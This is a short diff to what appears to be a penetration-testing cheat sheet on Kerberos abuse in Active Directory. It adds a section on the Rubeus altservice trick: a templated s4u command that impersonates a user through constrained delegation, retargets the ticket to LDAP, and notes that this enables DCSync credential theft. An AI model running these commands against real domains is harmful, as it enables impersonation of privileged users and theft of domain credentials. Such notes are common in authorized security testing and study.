@@ -64,3 +64,12 @@ Rubeus.exe createnetonly /program:<program to run> /domain:<domain> /user:<user 
 ```
 steal_token <pid from createnetonly command> 
 ```
+
+# Altservice
+
+* The SPN information in a ticket, is not encrypted and can be changed using the /altservice.
+
+```
+Rubeus.exe s4u /impersonateuser:<user to be impersonated> /msdsspn:<SPN that /user can delegate to> /user:<user with delegation rights> /altservice:ldap /ticket:<TGT for /user>
+```
+* LDAP would allow a dcsync attack
